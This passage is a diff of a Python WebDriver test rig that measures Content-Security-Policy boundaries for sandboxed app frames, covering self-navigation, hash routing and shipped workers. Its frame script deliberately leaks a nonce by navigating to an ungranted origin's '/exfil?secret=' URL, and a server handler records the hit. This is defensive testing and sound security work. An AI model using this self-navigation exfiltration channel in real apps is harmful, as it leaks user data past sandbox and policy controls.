@@ -106,6 +106,7 @@ import hashlib
 import http.server
 import json
 import os
+import re
 import socketserver
 import sys
 import threading
@@ -114,6 +115,11 @@ import urllib.error
 import urllib.request
 
 HERE = os.path.dirname(os.path.abspath(__file__))
+
+# Every request that reached `/exfil`, on any of the three origins. Appended
+# from the server threads; `list.append` is atomic, and nothing here races on a
+# read because a nav arm is only read after its own deadline has expired.
+HITS = []
 
 # The policy the product derives for an app that declared nothing, pinned so the
 # rig and the product cannot drift apart silently. The native gate
@@ -153,6 +159,20 @@ class Handler(http.server.BaseHTTPRequestHandler):
 
     def do_GET(self):
         path = self.path.split("?")[0]
+        if path == "/exfil":
+            # ⛔ THE EXFILTRATION RECORDER — and the only honest witness for the
+            # self-navigation arm. When the channel works the framed document
+            # is GONE (it navigated), so nothing in the browser can report it:
+            # `__R__` holds whatever the document said before it left, and the
+            # frame that would have posted a verdict no longer exists. The
+            # evidence is a request that ARRIVED, on an origin the frame was
+            # never granted, carrying the query string the app chose.
+            #
+            # Recorded with the full query so the NONCE can be checked: a hit
+            # from an earlier arm is otherwise indistinguishable from this
+            # arm's, and the arms differ only in the page policy.
+            HITS.append(self.path)
+            return self._send(b"recorded", "text/plain")
         if path in self.pages:
             body, ctype = self.pages[path]
             return self._send(body, ctype)
@@ -172,6 +192,16 @@ class Handler(http.server.BaseHTTPRequestHandler):
                 b'{"kind":"probe","data":{"probe":"nested-url","result":"allowed",'
                 b'"detail":"a URL child RAN"}}), \'*\');</script>',
                 "text/html",
+            )
+        if path == "/worker.js":
+            # A SHIPPED worker — a file at a URL, which is what
+            # `PROPOSAL-APP-CONVENTION-APPLICATION` DRAFT 4 §5.2's file set
+            # makes possible and what DRAFT 4 §5.1 distinguishes from a `blob:`
+            # worker (that one is `eval`). Served by all three origins, so an
+            # arm can start one same-origin or cross-origin by choosing a port.
+            return self._send(
+                b"self.postMessage('the shipped worker ran');",
+                "application/javascript",
             )
         if path == "/tone.wav":
             # 44-byte WAV header + one sample of silence: enough for `canplay`.
@@ -449,6 +479,282 @@ PAGE = """<!doctype html>
 """
 
 
+# ---------------------------------------------------------------------------
+# The SELF-NAVIGATION arms (`N1`…`N3`) — a separate page and a separate frame
+# script, deliberately.
+#
+# ⚠ **Why not a probe inside `FRAME_PROBES`.** The thing being measured
+# DESTROYS the document that would report it: once the channel works the frame
+# has left, so every later probe in that text would go missing and all ten
+# existing checks would turn into "the frame did not run". Isolating it is not
+# tidiness — a shared frame script cannot carry a probe that ends the frame.
+# ---------------------------------------------------------------------------
+
+NAV_PROBES = """
+<script>
+  function say(name, result, detail) {
+    parent.postMessage(JSON.stringify({kind: 'probe', data: {
+      probe: name, result: result, detail: detail || ''
+    }}), '*');
+  }
+  document.addEventListener('securitypolicyviolation', function (e) {
+    parent.postMessage(JSON.stringify({kind: 'violation', data: {
+      directive: e.violatedDirective || e.effectiveDirective || '?',
+      blocked: String(e.blockedURI || '').slice(0, 120)
+    }}), '*');
+  });
+  say('inline-script', 'ran');
+
+  var C = '__C__';
+
+  // The app has NO reach grant, and this is the arm that establishes it. If
+  // `fetch` to C were *allowed*, "the bytes got out" would say nothing about
+  // WHICH road they took — the ordinary one would be open and the navigation
+  // channel would be unmeasured. Same rule as S4: when a probe refuses, put
+  // something you already know is refused through the same call.
+  try {
+    fetch(C + '/ok.json', {cache: 'no-store'})
+      .then(function () { say('fetch-C', 'allowed'); })
+      .catch(function (e) { say('fetch-C', 'blocked', String(e).slice(0, 70)); });
+  } catch (e) { say('fetch-C', 'blocked', 'threw: ' + String(e).slice(0, 60)); }
+
+  // ⛔⛔ THE CHANNEL. Delayed so the two probes above are reported first — once
+  // this works there is no document left to report anything.
+  //
+  // **Nothing this document says is the verdict.** `attempted` means the
+  // assignment was reached, not that it travelled; the verdict is a request on
+  // the server (`HITS`), or the embedder's own `frame-src` violation.
+  setTimeout(function () {
+    say('self-navigation', 'attempted', 'location assigned');
+    try { location.href = C + '/exfil?secret=__NONCE__'; }
+    catch (e) { say('self-navigation-threw', 'threw', String(e).slice(0, 70)); }
+  }, 900);
+</script>
+"""
+
+NAV_PAGE = """<!doctype html>
+<html><head><meta charset="utf-8">__PAGE_POLICY__<title>nav probe</title></head>
+<body>
+<script>
+  window.__R__ = {probes: [], violations: []};
+  // ⭐ A BLOCKED FRAME NAVIGATION reports on the EMBEDDER, not in the frame:
+  // the policy that governs a nested context's navigation is this page's, so
+  // this is where the `frame-src` violation arrives. A rig that only relayed
+  // violations out of the frame (every other scenario in this file) would see
+  // nothing here and could not tell a closed channel from a broken arm.
+  document.addEventListener('securitypolicyviolation', function (e) {
+    window.__R__.violations.push({
+      directive: e.violatedDirective || e.effectiveDirective || '?',
+      blocked: String(e.blockedURI || '').slice(0, 120),
+      where: 'page'
+    });
+  });
+  addEventListener('message', function (e) {
+    var m; try { m = JSON.parse(e.data); } catch (x) { return; }
+    if (m.kind === 'probe') window.__R__.probes.push(m.data);
+    if (m.kind === 'violation') { m.data.where = 'frame'; window.__R__.violations.push(m.data); }
+  });
+</script>
+<iframe id="f" sandbox="__SANDBOX__" allow="screen-wake-lock *"></iframe>
+<script>
+  var bundle = '<!doctype html>\\n<html lang="en">\\n<head>\\n<meta charset="utf-8">\\n'
+    + __FRAME_POLICY__ + '<title>app</title>\\n</head>\\n<body>' + __PROBES__ + '</body></html>';
+  document.getElementById('f').setAttribute('srcdoc', bundle);
+</script>
+</body></html>
+"""
+
+
+# ⭐ The arm that says what the boundary COSTS an app, as against what it
+# denies. In-app routing is a navigation too — `location.hash = '#deep'` and
+# `history.pushState` are how a single-page app addresses its own views — and if
+# `frame-src` governed those, closing an exfiltration channel would have broken
+# every app that routes, which is a far worse trade than the one being made.
+#
+# Same-document navigation creates no new document, so CSP's navigation hook
+# should never see it. **That is a reading of the spec, and this file's own gate
+# comment says a reading is not a measurement** — the corpus has 0 catalogued
+# apps routing this way today (entity-apps' preview shell does, and it is not a
+# catalogued app), so this arm is about the apps that do not exist yet.
+HASH_PROBES = """
+<script>
+  function say(name, result, detail) {
+    parent.postMessage(JSON.stringify({kind: 'probe', data: {
+      probe: name, result: result, detail: detail || ''
+    }}), '*');
+  }
+  document.addEventListener('securitypolicyviolation', function (e) {
+    parent.postMessage(JSON.stringify({kind: 'violation', data: {
+      directive: e.violatedDirective || e.effectiveDirective || '?',
+      blocked: String(e.blockedURI || '').slice(0, 120)
+    }}), '*');
+  });
+  say('inline-script', 'ran');
+
+  // A fragment: the ordinary way a single-page app addresses its own views.
+  try {
+    location.hash = 'deep-view';
+    say('hash-routing',
+        location.hash === '#deep-view' ? 'allowed' : 'blocked',
+        'location.hash is now ' + JSON.stringify(location.hash));
+  } catch (e) { say('hash-routing', 'blocked', 'threw: ' + String(e).slice(0, 60)); }
+
+  // ⚠ `pushState` on an `about:srcdoc` document is expected to throw a
+  // SecurityError for a reason that has nothing to do with CSP — an opaque
+  // origin has no URL to push — so this arm is INFORMATIVE. It is here so the
+  // reason is on the record rather than rediscovered as a CSP bug.
+  try {
+    history.pushState({}, '', '#pushed');
+    say('pushstate', 'allowed', 'hash is ' + JSON.stringify(location.hash));
+  } catch (e) {
+    say('pushstate', 'blocked', String(e.name || e).slice(0, 60));
+  }
+
+  // The document must still be ALIVE after both — a frame that navigated away
+  // could not post this.
+  setTimeout(function () { say('still-running', 'yes', 'the document survived routing'); }, 300);
+</script>
+"""
+
+
+# ---------------------------------------------------------------------------
+# ⛔⛔ The SHIPPED-WORKER arms (`W1`…`W4`) — `APP-25` / `APP-28`.
+#
+# DRAFT 4 §1 states the fact and says it is unmeasured: *"a dedicated worker's
+# script must be same-origin with the document that starts it. So a shipped
+# worker runs only if the payload's document runs AT THE RELEASE'S ORIGIN, not
+# in an opaque one."* It then makes §5.2's file set serve from a
+# release-scoped origin — and whether `worker` is implementable **at all**
+# turns on which of those two properties the engine actually enforces:
+#
+#   · if a URL-delivered frame can start a worker from its own URL-origin even
+#     while `sandbox` holds it in an OPAQUE origin (`W4`), the file set can be
+#     sandboxed and served and both MUSTs hold at once.
+#   · if it cannot, then `worker` costs `allow-same-origin` relative to a
+#     per-release origin — a deployment with real DNS cost, and a different
+#     design.
+#
+# ⭐ Every arm reports `location.origin` and `document.origin`, so *"the frame
+# is opaque"* is READ rather than assumed. That is the difference between
+# measuring the platform and restating the sandbox table.
+W_PROBES = """
+<script>
+  function say(name, result, detail) {
+    parent.postMessage(JSON.stringify({kind: 'probe', data: {
+      probe: name, result: result, detail: detail || ''
+    }}), '*');
+  }
+  document.addEventListener('securitypolicyviolation', function (e) {
+    parent.postMessage(JSON.stringify({kind: 'violation', data: {
+      directive: e.violatedDirective || e.effectiveDirective || '?',
+      blocked: String(e.blockedURI || '').slice(0, 120)
+    }}), '*');
+  });
+  say('inline-script', 'ran');
+
+  // ⚠⚠ `location.origin` IS NOT AN OPACITY WITNESS, and this arm is how we
+  // know: measured 2026-11-04, a frame served from B **without**
+  // `allow-same-origin` reports `location.origin === "http://…:8702"` — the
+  // URL's origin — while its EFFECTIVE origin is opaque. Only `srcdoc` reports
+  // `"null"`. So reading this field would have said W3 and W4 were the same
+  // document, and the pair's whole conclusion would have rested on the sandbox
+  // table rather than on a measurement.
+  try {
+    say('origin', String(location.origin), 'document.origin=' + String(document.origin));
+  } catch (e) { say('origin', 'threw', String(e).slice(0, 60)); }
+
+  // ⭐ THE REAL OPACITY WITNESS. Same-origin storage throws `SecurityError` in
+  // an opaque origin and answers in a real one — so this is the probe that
+  // makes "the only difference between W3 and W4 is the effective origin" a
+  // reading rather than an assumption.
+  try {
+    localStorage.getItem('probe');
+    say('storage', 'allowed', 'a real origin: same-origin storage answered');
+  } catch (e) {
+    say('storage', 'blocked', 'opaque origin: ' + String(e.name || e).slice(0, 40));
+  }
+
+  var KIND = '__WORKER_KIND__', URL_ = '__WORKER_URL__';
+  try {
+    var src = URL_;
+    if (KIND === 'blob') {
+      src = URL.createObjectURL(new Blob(
+        ["self.postMessage('the blob worker ran');"], {type: 'text/javascript'}));
+    }
+    var w = new Worker(src);
+    w.onmessage = function (e) { say('worker', 'allowed', String(e.data).slice(0, 60)); };
+    // ⚠ `onerror` is the only asynchronous refusal road, and a worker whose
+    // SCRIPT is refused reports here rather than throwing at construction.
+    w.onerror = function (e) {
+      say('worker', 'blocked', 'onerror: ' + String((e && e.message) || '').slice(0, 60));
+    };
+    setTimeout(function () { say('worker-timeout', 'no-verdict'); }, 2500);
+  } catch (e) {
+    // The SYNCHRONOUS refusal road: a cross-origin worker script throws a
+    // SecurityError at `new Worker`, which is a different fact from a CSP
+    // refusal and has to be reported as itself.
+    say('worker', 'blocked', 'threw ' + String(e.name || e) + ': '
+        + String(e.message || '').slice(0, 60));
+  }
+</script>
+"""
+
+# A frame delivered by URL, for the arms where the document must have a real
+# URL-origin. The policy travels in the served bytes — which is also arch's
+# §5.2 MUST (*"every response carries the release's granted policy"*), so this
+# arm is shaped like the thing it is measuring rather than like a rig.
+W_SHELL = """<!doctype html>
+<html><head><meta charset="utf-8">__FRAME_POLICY__<title>app</title></head>
+<body>__PROBES__</body></html>
+"""
+
+W_PAGE_URL = """<!doctype html>
+<html><head><meta charset="utf-8">__PAGE_POLICY__<title>worker probe</title></head>
+<body>
+<script>
+  window.__R__ = {probes: [], violations: []};
+  addEventListener('message', function (e) {
+    var m; try { m = JSON.parse(e.data); } catch (x) { return; }
+    if (m.kind === 'probe') window.__R__.probes.push(m.data);
+    if (m.kind === 'violation') window.__R__.violations.push(m.data);
+  });
+</script>
+<iframe id="f" sandbox="__SANDBOX__" src="__FRAME_SRC__"></iframe>
+</body></html>
+"""
+
+
+def w_probes_text(kind, url):
+    return W_PROBES.replace("__WORKER_KIND__", kind).replace("__WORKER_URL__", url)
+
+
+def nav_probes_text(c, nonce, probes="exfil"):
+    if probes == "hash":
+        return HASH_PROBES
+    return NAV_PROBES.replace("__C__", c).replace("__NONCE__", nonce)
+
+
+def nav_page_for(scenario, c, nonce):
+    probes = nav_probes_text(c, nonce, scenario.get("probes", "exfil"))
+    tag = ""
+    if scenario["frame_policy"]:
+        tag = '<meta http-equiv="Content-Security-Policy" content="%s">\\n' % (
+            scenario["frame_policy"]
+        )
+    page_tag = ""
+    if scenario["page_policy"]:
+        page_tag = (
+            '<meta http-equiv="Content-Security-Policy" content="%s">'
+            % scenario["page_policy"]
+        )
+    return (
+        NAV_PAGE.replace("__PAGE_POLICY__", page_tag)
+        .replace("__SANDBOX__", scenario.get("sandbox", "allow-scripts allow-downloads"))
+        .replace("__FRAME_POLICY__", js_string(tag))
+        .replace("__PROBES__", js_string(probes))
+    )
+
+
 def probes_text(b, c):
     """The frame's script, with the run's origins in it.
 
@@ -677,7 +983,256 @@ SCENARIOS = [
         "frame_policy": "old-floor",
         "page_policy": "",
     },
+    {
+        # ⭐⭐ **S1 AND S2 AGAIN, UNDER THE PAGE POLICY `N2` ADDS** — and these
+        # two arms are why the fix is one directive rather than a tidy one.
+        #
+        # Finding 4 of the 2026-10-20 run: a page policy INTERSECTS with the
+        # frame's, and in S3 it cut a granted origin AND took
+        # `WebAssembly.compile` down with it, because the *page's* policy had no
+        # `'wasm-unsafe-eval'`. Neither failure pointed at the page. So adding
+        # ANY page policy to the browser delivery is the shape of a change that
+        # breaks every app and blames the app.
+        #
+        # The claim these arms test is narrow and exact: a page policy carrying
+        # **only** `frame-src` has no `default-src` to fall back to, so there is
+        # nothing for `connect-src` or `script-src` to intersect WITH, and the
+        # frame's own policy stays the only one that decides. That is a reading
+        # of the spec until an engine says so — read S11 against S1 and S12
+        # against S2, probe for probe. **Any difference is the trap, sprung.**
+        "id": "S11",
+        "name": "the pinned floor, under the FIX's page policy — identical to S1?",
+        "frame_policy": "pinned",
+        "page_policy": "frame-src 'self' blob:",
+    },
+    {
+        "id": "S12",
+        "name": "connect granted to B, under the FIX's page policy — identical to S2?",
+        "frame_policy": None,
+        "page_policy": "frame-src 'self' blob:",
+    },
 ]
+
+
+# ⛔⛔ The self-navigation arms. One subject, three page policies — our two
+# shipped deliveries and the fix — and the frame policy held constant at the
+# floor an app that declared nothing gets. The frame is identical in all three;
+# **only the embedder's policy varies**, which is the whole claim.
+NAV_SCENARIOS = [
+    {
+        # ⚠ The control is `page_policy: ""` **literally**, not
+        # `browser_page_policy()`. It has to stay the pre-policy behaviour — the
+        # browser delivery exactly as it shipped until 2026-11-04 — because its
+        # job is to EXFILTRATE SUCCESSFULLY. Reading the shipped file here would
+        # make the control a copy of the fix the day the fix landed, and the arm
+        # that proves the rig can see the channel would quietly stop proving it.
+        "id": "N1",
+        "name": "CONTROL — no page policy (the browser delivery as it shipped), app granted nothing",
+        "frame_policy": "pinned",
+        "page_policy": "",
+    },
+    {
+        # ⭐ The FIX, read out of `index.html` rather than spelled here. Delete
+        # the tag from the shipped file and this arm becomes N1 and fails — which
+        # is the failure mode worth having, and the one a copy cannot give you.
+        "id": "N2",
+        "name": "the FIX — the BROWSER delivery's own page policy, read from index.html",
+        "frame_policy": "pinned",
+        "page_policy": "browser",
+    },
+    {
+        "id": "N3",
+        "name": "the DESKTOP shell's own page policy, read from tauri.conf.json",
+        "frame_policy": "pinned",
+        "page_policy": None,
+    },
+    {
+        # What the boundary COSTS, under the policy we ship.
+        "id": "N4",
+        "name": "in-app routing under the FIX — does the boundary break a hash router?",
+        "frame_policy": "pinned",
+        "page_policy": "browser",
+        "probes": "hash",
+    },
+]
+
+
+# ⛔⛔ `APP-25` / `APP-28`. Four arms, and the pair that decides the design is
+# `W3` vs `W4`: same origin for the document and the worker script in both, and
+# **only the sandbox's `allow-same-origin` differs**.
+W_SCENARIOS = [
+    {
+        # CONTROL. The shape 9 corpus apps ship today, and the one DRAFT 4 §5.1
+        # rules is `eval`. If this does not run, the rig cannot start a worker
+        # and nothing below means anything.
+        "id": "W1",
+        "name": "CONTROL — opaque srcdoc frame, worker from a blob: of its own bytes",
+        "delivery": "srcdoc",
+        "sandbox": "allow-scripts",
+        "worker": "blob",
+        "worker_src": "blob:",
+    },
+    {
+        # The shape a file set would take if the payload stayed `srcdoc`: an
+        # opaque document reaching for a file at a real origin.
+        "id": "W2",
+        "name": "opaque srcdoc frame, worker from a URL at the serving origin",
+        "delivery": "srcdoc",
+        "sandbox": "allow-scripts",
+        "worker": "url-b",
+        "worker_src": "__B__",
+    },
+    {
+        # ⭐ The file set as DRAFT 4 §5.2 describes it: the document runs AT the
+        # release's own origin and the worker is a file beside it.
+        "id": "W3",
+        "name": "frame served from origin B with allow-same-origin, worker from B",
+        "delivery": "url-b",
+        "sandbox": "allow-scripts allow-same-origin",
+        "worker": "url-b",
+        "worker_src": "'self' __B__",
+    },
+    {
+        # ⭐⭐ THE DECIDING ARM. Identical to W3 but WITHOUT
+        # `allow-same-origin`, so the document's URL-origin is B and its
+        # *effective* origin is opaque. If the worker still runs, a file set can
+        # be both sandboxed and served and `worker` costs nothing extra. If it
+        # does not, `worker` is only implementable by handing the app
+        # `allow-same-origin` at a per-release origin — which is a deployment
+        # requirement (real DNS), not a code change.
+        "id": "W4",
+        "name": "frame served from origin B, sandbox WITHOUT allow-same-origin, worker from B",
+        "delivery": "url-b",
+        "sandbox": "allow-scripts",
+        "worker": "url-b",
+        "worker_src": "'self' __B__",
+    },
+]
+
+
+def w_page_for(scenario, origin_b, pages_b):
+    """Build one shipped-worker arm, and write origin B's shell when needed."""
+    url = origin_b + "/worker.js" if scenario["worker"].startswith("url") else ""
+    probes = w_probes_text(scenario["worker"], url)
+    # The frame's policy: the floor with `worker` granted, then `worker-src`
+    # replaced by the arm's own source list — because the floor can only ever
+    # say `blob:` (`WORKER_SRC_GRANTED`), and an arm measuring a shipped worker
+    # under a blob-only directive would measure our policy's limitation instead
+    # of the platform's. **Both limits are real and they are different
+    # findings**: this one is the platform's.
+    policy = cutover_policy(script_hashes(probes))
+    want = scenario["worker_src"].replace("__B__", origin_b)
+    policy = re.sub(r"worker-src[^;]*;", f"worker-src {want};", policy, count=1)
+    tag = '<meta http-equiv="Content-Security-Policy" content="%s">\\n' % policy
+    if scenario["delivery"] == "srcdoc":
+        return (
+            PAGE.replace("__PAGE_POLICY__", "")
+            .replace("__SANDBOX__", scenario["sandbox"])
+            .replace("__FRAME_POLICY__", js_string(tag))
+            .replace("__PROBES__", js_string(probes))
+        )
+    shell = W_SHELL.replace("__FRAME_POLICY__", tag).replace("__PROBES__", probes)
+    pages_b["/shell.html"] = (shell.encode(), "text/html; charset=utf-8")
+    return (
+        W_PAGE_URL.replace("__PAGE_POLICY__", "")
+        .replace("__SANDBOX__", scenario["sandbox"])
+        .replace("__FRAME_SRC__", origin_b + "/shell.html")
+    )
+
+
+def run_w_scenario(base, sid, origin_a, scenario, pages, pages_b, origin_b):
+    pages["/probe.html"] = (
+        w_page_for(scenario, origin_b, pages_b).encode(),
+        "text/html; charset=utf-8",
+    )
+    wd("POST", f"{base}/session/{sid}/url", {"url": origin_a + "/probe.html"})
+    got = {"probes": [], "violations": []}
+    deadline = time.time() + 8
+    while time.time() < deadline:
+        r = wd(
+            "POST",
+            f"{base}/session/{sid}/execute/sync",
+            {"script": "return JSON.stringify(window.__R__ || {})", "args": []},
+        )["value"]
+        try:
+            now = json.loads(r or "{}")
+        except ValueError:
+            now = {}
+        if len(now.get("probes", [])) >= len(got["probes"]):
+            got = {
+                "probes": now.get("probes", []),
+                "violations": now.get("violations", []),
+            }
+        # Four probes is the full set: `inline-script`, `origin`, `storage`,
+        # `worker`. ⚠ Bump this with the probe set — a stale count returns
+        # early, drops the last arm, and reads as "the frame did not report".
+        if len(got["probes"]) >= 4:
+            return got
+        time.sleep(0.4)
+    return got
+
+
+def browser_page_policy():
+    """The SPA shell's own page policy, READ OUT OF `index.html`.
+
+    ⚠ **Read, never copied** — the same rule as [`shell_page_policy`]: a
+    scenario carrying its own copy of the subject proves the copy. That rule
+    earned itself on this exact question, in the S6 comment above: a paragraph
+    in `src/app_reach.rs` said *"our page emits none today"* on the strength of
+    a grep of this file, and the DESKTOP had been sending one the whole time.
+
+    **An absent tag returns `""`, and that is a measurement rather than a
+    failure** — it is the browser delivery as it shipped until 2026-11-04, and
+    `N1` is the arm that says what that cost.
+    """
+    page = os.path.join(HERE, "..", "..", "..", "index.html")
+    with open(page, encoding="utf-8") as f:
+        html = f.read()
+    m = re.search(
+        r'<meta\s+http-equiv="Content-Security-Policy"\s+content="([^"]*)"', html
+    )
+    return m.group(1) if m else ""
+
+
+def run_nav_scenario(base, sid, origin_a, scenario, pages, c, nonce):
+    """Drive one self-navigation arm and read the server, not the browser.
+
+    ⚠ **There is no early exit.** Every other arm stops as soon as its nine
+    probes have verdicts; here the thing being waited for is a request that may
+    never come, and *"nothing arrived yet"* is byte-identical to *"nothing will
+    arrive"* until the deadline expires. So the deadline is spent in full, both
+    ways — a fast pass would make the closed arm unfalsifiable.
+    """
+    before = len(HITS)
+    pages["/probe.html"] = (
+        nav_page_for(scenario, c, nonce).encode(),
+        "text/html; charset=utf-8",
+    )
+    wd("POST", f"{base}/session/{sid}/url", {"url": origin_a + "/probe.html"})
+    got = {"probes": [], "violations": []}
+    deadline = time.time() + 6
+    while time.time() < deadline:
+        # ⚠ Read `__R__` off the PAGE, which survives; the frame may be gone.
+        # And keep the best read rather than the last: after a successful
+        # navigation some engines re-run nothing, but a re-read that races the
+        # unload can come back empty, and an empty read is not a retraction.
+        r = wd(
+            "POST",
+            f"{base}/session/{sid}/execute/sync",
+            {"script": "return JSON.stringify(window.__R__ || {})", "args": []},
+        )["value"]
+        try:
+            now = json.loads(r or "{}")
+        except ValueError:
+            now = {}
+        if len(now.get("probes", [])) >= len(got["probes"]):
+            got = {
+                "probes": now.get("probes", []),
+                "violations": now.get("violations", []),
+            }
+        time.sleep(0.5)
+    got["hits"] = [h for h in HITS[before:] if nonce in h]
+    return got
 
 
 def shell_page_policy():
@@ -843,7 +1398,14 @@ def main(argv):
     origin_c = f"http://{args.host}:{args.port_c}"
 
     pages = {}
-    servers = [serve(args.port_a, pages), serve(args.port_b), serve(args.port_c)]
+    # ⚠ Origin B gets its own page dict (`pages_b`), not a share of A's. The
+    # shipped-worker arms need a document served from a DIFFERENT origin than
+    # the embedding page — that is the whole subject — and writing the shell
+    # into A's dict would serve it from A and quietly measure the same-origin
+    # case four times. (`serve(port, None)` would also re-enter the `pages or {}`
+    # bug this file's header records.)
+    pages_b = {}
+    servers = [serve(args.port_a, pages), serve(args.port_b, pages_b), serve(args.port_c)]
     base = args.webdriver.rstrip("/")
 
     # ⭐ The frame's own script hashes, from the exact text the frame will
@@ -866,6 +1428,27 @@ def main(argv):
         if s["page_policy"] is None:
             s["page_policy"] = shell_page_policy()
 
+    # The nav arms pin the frame's script too — a different document, so a
+    # different hash set. Substituting S1's would leave the frame unable to run
+    # its own script, and `N1` would then report a closed channel for the one
+    # reason that is not the policy.
+    nonce = "n" + hashlib.sha256(origin_a.encode()).hexdigest()[:12]
+    for s in NAV_SCENARIOS:
+        if s["frame_policy"] == "pinned":
+            # ⚠ Per ARM, not once: `N4` carries a different frame script, so a
+            # hash list computed from `N1`'s text pins nothing `N4` contains and
+            # its frame would not run its own script at all — which would read
+            # as "the boundary broke the router".
+            s["frame_policy"] = pinned_policy(
+                script_hashes(
+                    nav_probes_text(origin_c, nonce, s.get("probes", "exfil"))
+                )
+            )
+        if s["page_policy"] == "browser":
+            s["page_policy"] = browser_page_policy()
+        elif s["page_policy"] is None:
+            s["page_policy"] = shell_page_policy()
+
     print(f">>> csp-probe: {args.browser} via {base}")
     print(f"    A(page)={origin_a}  B(granted)={origin_b}  C(ungranted)={origin_c}")
     print(f"    pinned DENY policy: {POLICY_DENY}")
@@ -877,6 +1460,40 @@ def main(argv):
             got = run_scenario(base, sid, origin_a, s, pages, origin_b, origin_c)
             results[s["id"]] = got
             print(f"\n=== {s['id']} — {s['name']}")
+            for p in got.get("probes", []):
+                d = f"  ({p['detail']})" if p.get("detail") else ""
+                print(f"    {p['probe']:16s} {p['result']}{d}")
+            for v in got.get("violations", []):
+                print(f"    ↳ violation: {v['directive']} blocked {v['blocked']}")
+            if not got.get("probes"):
+                print("    (nothing reported — the frame did not run)")
+
+        print(f"\n>>> self-navigation arms. browser page policy: "
+              f"{browser_page_policy()!r}")
+        for s in NAV_SCENARIOS:
+            got = run_nav_scenario(base, sid, origin_a, s, pages, origin_c, nonce)
+            results[s["id"]] = got
+            print(f"\n=== {s['id']} — {s['name']}")
+            print(f"    page policy: {s['page_policy'] or '(none)'}")
+            for p in got.get("probes", []):
+                d = f"  ({p['detail']})" if p.get("detail") else ""
+                print(f"    {p['probe']:16s} {p['result']}{d}")
+            for v in got.get("violations", []):
+                print(
+                    f"    ↳ violation ({v.get('where', '?')}): "
+                    f"{v['directive']} blocked {v['blocked']}"
+                )
+            hits = got.get("hits", [])
+            print(f"    ⇒ requests that REACHED the ungranted origin: {len(hits)}")
+            for h in hits:
+                print(f"       {h}")
+
+        print("\n>>> shipped-worker arms (APP-25 / APP-28)")
+        for s in W_SCENARIOS:
+            got = run_w_scenario(base, sid, origin_a, s, pages, pages_b, origin_b)
+            results[s["id"]] = got
+            print(f"\n=== {s['id']} — {s['name']}")
+            print(f"    sandbox: {s['sandbox']}  ·  worker-src: {s['worker_src']}")
             for p in got.get("probes", []):
                 d = f"  ({p['detail']})" if p.get("detail") else ""
                 print(f"    {p['probe']:16s} {p['result']}{d}")
@@ -1098,6 +1715,173 @@ def verdict(results):
         f"later silently reduces every app's granted reach.\n"
         f"       'allowed' ⇒ it does NOT inherit, and a page policy cannot be our backstop."
     )
+
+    # ── ⛔⛔ the SELF-NAVIGATION arms ────────────────────────────────────────
+    #
+    # The reading order is forced and it is not the obvious one. `N1` is the
+    # CONTROL and it is an arm that must SUCCEED at exfiltrating: if the bytes
+    # do not get out with no page policy at all, then this rig cannot observe
+    # the channel and every closed verdict below is the rig. Same rule as S4,
+    # one directive over.
+    def hits(sid):
+        return results.get(sid, {}).get("hits", [])
+
+    print("\n=== VERDICT — the self-navigation channel")
+    n1_fetch = r("N1", "fetch-C")
+    print(
+        f"  N1 the app's ordinary road to C (no reach granted): {n1_fetch}  "
+        f"← must be 'blocked', or the channel is unmeasured"
+    )
+    if n1_fetch != "blocked":
+        print(
+            "  ⛔ INCONCLUSIVE — the frame could reach C by plain `fetch`, so a request "
+            "arriving at /exfil says nothing about WHICH road it took. Fix the frame policy."
+        )
+        return 2
+    if not hits("N1"):
+        print(
+            "  ⛔ INCONCLUSIVE — with NO page policy the frame's self-navigation did not "
+            "reach the ungranted origin either, so every 'closed' below is this rig and not "
+            "a policy. The channel is either already shut by something unaccounted for, or "
+            "the arm is broken. Do not read N2/N3."
+        )
+        return 2
+    print(
+        f"  ✅ control holds: the channel is REAL and LIVE — {len(hits('N1'))} request(s) "
+        f"reached the ungranted origin from an app granted nothing:\n"
+        f"       {hits('N1')[0]}"
+    )
+
+    nav_checks = [
+        # The fix, both halves. The absent hit is the security property; the
+        # violation is the engine naming the directive that did it, which is
+        # what keeps "closed" apart from "the arm did not fire this time".
+        ("N2 the fix BLOCKS the self-navigation", not hits("N2"), True),
+        (
+            "N2 …and the engine names frame-src as the cause",
+            bool(blocked_by("N2", "frame")),
+            True,
+        ),
+        # ⭐ The asymmetry, measured rather than inferred from reading two config
+        # files. If this fails, the desktop was open too and the finding is
+        # bigger than the fix.
+        ("N3 the DESKTOP delivery was ALREADY closed", not hits("N3"), True),
+        # ⭐ What it COSTS. A boundary that also broke in-app routing would be a
+        # bad trade, and 0 catalogued apps route this way *today* is not a
+        # reason to leave it unmeasured.
+        ("N4 a hash router still works under the boundary", r("N4", "hash-routing"), "allowed"),
+        ("N4 …and the document survived routing", r("N4", "still-running"), "yes"),
+    ]
+    for name, got, want in nav_checks:
+        ok = got == want
+        print(f"  {'✅' if ok else '❌'} {name}: {got} (want {want})")
+        if not ok:
+            fails.append(name)
+
+    # ⭐ The regression pair, read probe for probe rather than as a summary:
+    # this is the half that says the fix costs the 52-app corpus nothing.
+    print("\n=== VERDICT — does the page policy narrow the frame's? (S11 vs S1, S12 vs S2)")
+    # ⚠⚠ **Only a NARROWING move is a failure here, and that is a property of
+    # the mechanism rather than a tolerance.**
+    #
+    # A page policy intersects with the frame's (S3), so the only thing adding
+    # one can do is take a capability AWAY. A probe that moves
+    # `blocked → allowed` therefore cannot have been caused by the directive
+    # under test — there is no route by which adding a policy grants something —
+    # so such a move is rig noise and reading it as a failure would be reading
+    # the instrument as the subject.
+    #
+    # It is not hypothetical: measured 2026-11-04 (Firefox 149), `font-data`
+    # reported `blocked` in S1 and `allowed` in S11 under byte-identical
+    # policies, while S2/S12 — the same page-policy difference — had it
+    # `allowed` both times. The arm's own doc above already says its load result
+    # is not evidence (`document.fonts.load` resolves either way, and the stub's
+    # base64 is not a parseable font); the `font-src` violation is. So the
+    # widening direction is reported and not counted, and the gate stays aimed
+    # at the one direction that would mean the trap had sprung.
+    LOST = ("blocked", "missing", "no-verdict")
+    for base_sid, fix_sid in (("S1", "S11"), ("S2", "S12")):
+        names = [p["probe"] for p in results.get(base_sid, {}).get("probes", [])]
+        for probe in names:
+            a, b2 = r(base_sid, probe), r(fix_sid, probe)
+            if a == b2:
+                mark, note = "✅", ""
+            elif b2 in LOST:
+                # The trap: the page policy took something away.
+                mark, note = "❌", "  ⛔ NARROWED — the page policy cut this"
+                fails.append(f"{fix_sid} {probe} narrowed")
+            else:
+                mark, note = (
+                    "⚠",
+                    "  (widened ⇒ not the directive: an intersecting policy "
+                    "cannot grant. Rig noise; see the comment.)",
+                )
+            print(
+                f"  {mark} {base_sid}/{fix_sid} {probe:18s} {a} → {b2}{note}"
+            )
+    # The half of `font-data` that IS evidence, read directly rather than
